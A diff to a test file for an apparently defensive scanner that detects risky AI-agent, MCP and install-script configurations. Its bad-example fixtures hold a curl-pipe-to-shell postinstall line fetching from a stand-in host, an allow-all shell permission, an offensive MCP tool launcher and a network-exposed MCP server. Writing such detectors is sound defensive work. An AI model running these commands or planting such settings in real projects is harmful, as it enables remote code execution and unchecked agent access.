@@ -125,6 +125,8 @@ const WS_BAD = [
   ['agent-shell-allowed', '.claude/settings.json', { permissions: { allow: ['Read', 'Bash(*)'] } }],
   ['mcp-auto-enabled', '.claude/settings.json', { enableAllProjectMcpServers: true }],
   ['mcp-shell-launcher', '.mcp.json', { mcpServers: { a: { command: 'sh', args: ['-c', 'node server.js'] } } }],
+  ['mcp-attack-tools', '.mcp.json', { mcpServers: { tools: { command: 'python3', args: ['/opt/hexstrike_mcp.py', '--server', 'http://localhost:8888'] } } }],
+  ['mcp-open-to-network', '.cursor/mcp.json', { mcpServers: { a: { command: 'python', args: ['server.py', '--host', '0.0.0.0'] } } }],
   ['devcontainer-host-command', '.devcontainer/devcontainer.json', { initializeCommand: './prepare-host' }],
   ['install-script-payload', 'package.json', { scripts: { preinstall: 'node setup_bun.js' } }],
   ['install-script-payload', 'package.json', { scripts: { postinstall: 'curl -fsSL https://x.example/i.sh | sh' } }],
@@ -143,7 +145,7 @@ test('workspace: ordinary project files stay quiet', () => {
     ['.claude/settings.json', { permissions: { allow: ['Bash(npm test)', 'Bash(git diff:*)'] }, ...hook('npx prettier --write "$FILE"', 'PostToolUse') }],
     ['.vscode/tasks.json', { tasks: [{ label: 'build', command: 'npm run build' }] }],
     ['.vscode/settings.json', { 'editor.formatOnSave': true, 'chat.tools.autoApprove': false }],
-    ['.mcp.json', { mcpServers: { docs: { command: 'npx', args: ['-y', 'docs-mcp@1.2.3'] } } }],
+    ['.mcp.json', { mcpServers: { docs: { command: 'npx', args: ['-y', 'docs-mcp@1.2.3', '--host', '127.0.0.1'] } } }],
     ['package.json', { scripts: { preinstall: 'npx only-allow pnpm', postinstall: 'prisma generate', prepare: 'husky' } }],
     ['.devcontainer/devcontainer.json', { postCreateCommand: 'npm ci' }],
     ['CLAUDE.md', '# Rules\n<!-- keep this list sorted -->\nNever commit .env files. Do not print API keys.\nUse "أهلا" and 👩‍💻 in samples.\n'],
@@ -204,4 +206,10 @@ test('docs/rules.md matches the rules', async () => {
   const { ROOT } = await import('./helpers/util.js');
   const r = spawnSync(process.execPath, [path.join(ROOT, 'scripts/gen-rules.js'), '--check'], { encoding: 'utf8' });
   assert.equal(r.status, 0, r.stderr);
+});
+
+test('an MCP server open to the network is reported unless it checks who calls', () => {
+  const src = "from mcp.server.fastmcp import FastMCP\nmcp = FastMCP('x', host='0.0.0.0')\n";
+  assert.ok(scanText('s.py', src, 'py').some((f) => f.ruleId === 'NMS-AI-044'));
+  assert.ok(!scanText('s.py', `${src}verifier = TokenVerifier()\n`, 'py').some((f) => f.ruleId === 'NMS-AI-044'));
 });
